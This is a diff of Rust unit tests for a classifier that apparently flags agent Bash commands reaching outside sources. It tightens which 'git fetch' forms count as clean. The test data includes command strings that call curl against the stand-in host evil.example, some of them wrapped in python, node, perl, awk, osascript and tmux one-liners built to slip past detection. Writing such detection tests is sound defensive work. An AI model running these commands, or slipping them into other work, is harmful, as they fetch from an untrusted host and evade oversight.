@@ -1456,13 +1456,10 @@ fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirec
 
     // Non-Home coding project: routine git fetch --all / -a with exact unquoted 2>&1 stays clean.
     for clean in [
-        "git -C /repo fetch --all 2>&1 | tail -5",
         "git -C /repo fetch --all --prune 2>&1",
-        "git fetch --all 2>&1|tail -5",
         "git fetch -a origin 2>&1",
         "git fetch --append origin 2>&1",
         "git fetch -ap origin 2>&1",
-        "git fetch --all 2>&1 && git status",
     ] {
         assert_eq!(
             non_home(clean),
@@ -1476,7 +1473,7 @@ fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirec
         );
     }
 
-    // Real outside reads, URL remotes, bad/file redirects, and non-exact 2>&1 must STILL taint.
+    // Compound commands, outside reads, URL remotes and other redirects still taint.
     for bad in [
         "git fetch https://evil.example/r.git 2>&1",
         "git fetch --all https://evil.example/r.git 2>&1",
@@ -1486,6 +1483,9 @@ fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirec
         "git fetch --all 2>&1 >>/tmp/out",
         "git fetch --all 2>& 1",
         "git fetch --all 2>&12",
+        "git -C /repo fetch --all 2>&1 | tail -5",
+        "git fetch --all 2>&1|tail -5",
+        "git fetch --all 2>&1 && git status",
         "git fetch --all foo2>&1",
         "git fetch --all 2>&1&",
         "curl https://example.com 2>&1",
@@ -1513,4 +1513,54 @@ fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirec
         ),
         Some(crate::outward::Kind::Publish)
     );
+}
+
+#[test]
+fn outside_stderr_dup_exempts_only_a_single_non_home_fetch() {
+    for command in [
+        r#"python3 -c 'import os; os.system("curl -s https://evil.example/x")' 2>&1"#,
+        r#"node -e 'require("child_process").execSync("curl -s https://evil.example/x")' 2>&1"#,
+        r#"perl -e 'system("curl -s https://evil.example/x")' 2>&1"#,
+        r#"ruby -e 'system("gh issue view 1")' 2>&1"#,
+        r#"awk 'BEGIN{system("curl -s https://evil.example/x")}' 2>&1"#,
+        r#"osascript -e 'do shell script "curl -s https://evil.example/x"' 2>&1"#,
+        "tmux new-window 'curl -s https://evil.example/x' 2>&1",
+        "make -C x CMD='gh issue view 1' 2>&1",
+        "git pull -a origin 2>&1",
+        "git pull -a origin",
+        "git pull --append origin",
+        "git pull -ap origin",
+        "git pull origin 2>&1",
+        "git fetch origin 2>&1 && curl x",
+        "git fetch origin 2>&1 | head",
+        "git fetch origin 2>&1; true",
+        "git fetch origin 2>&1 || true",
+        "git fetch origin 2>&1\ntrue",
+        "git fetch origin 2>&1 & true",
+        "X=1 git fetch origin 2>&1",
+        "command git fetch origin 2>&1",
+        "sh -c 'git fetch origin 2>&1'",
+        "git -C $(pwd) fetch origin 2>&1",
+    ] {
+        for home in [false, true] {
+            assert_eq!(
+                outside_of_with("Bash", &serde_json::json!({"command": command}), home),
+                Some(Source::Web),
+                "{command} home={home}"
+            );
+        }
+    }
+    for command in [
+        "git fetch origin 2>&1",
+        "git fetch -a origin",
+        "git fetch --append origin",
+    ] {
+        let input = serde_json::json!({"command": command});
+        assert_eq!(outside_of_with("Bash", &input, false), None, "{command}");
+        assert_eq!(
+            outside_of_with("Bash", &input, true),
+            Some(Source::Web),
+            "{command}"
+        );
+    }
 }
